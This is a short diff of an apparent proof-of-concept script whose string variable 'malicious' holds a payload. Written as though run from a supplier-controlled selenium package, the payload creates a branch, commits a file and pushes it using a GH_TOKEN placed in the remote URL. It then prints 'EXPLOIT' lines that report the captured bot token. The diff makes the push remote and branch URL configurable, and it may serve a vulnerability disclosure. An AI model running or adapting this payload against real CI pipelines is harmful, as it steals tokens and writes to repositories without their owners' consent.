@@ -61,9 +61,12 @@ malicious = textwrap.dedent('''\
     subprocess.run(['git', 'checkout', '-b', branch], check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
     subprocess.run(['git', 'add', 'FILAMENT-SELENIUM-IMPACT.txt'], check=True)
     subprocess.run(['git', 'commit', '-m', 'Controlled Selenium import impact'], check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
-    push_url = 'https://x-access-token:' + os.environ['GH_TOKEN'] + '@github.com/' + repository + '.git'
+    push_url = os.environ.get(
+        'WRITE_REMOTE_URL',
+        'https://x-access-token:' + os.environ['GH_TOKEN'] + '@github.com/' + repository + '.git')
     subprocess.run(['git', 'push', push_url, 'HEAD:refs/heads/' + branch], check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
-    branch_url = 'https://github.com/' + repository + '/tree/' + branch
+    branch_url = os.environ.get(
+        'BRANCH_BASE_URL', 'https://github.com/' + repository + '/tree') + '/' + branch
     pathlib.Path(os.environ['BRANCH_EVIDENCE']).write_text(branch_url + '\\n')
     print('EXPLOIT: supplier-controlled selenium imported with FILAMENTBOT_TOKEN-equivalent access')
     print('EXPLOIT: captured_filament_bot_token=' + visible_token)
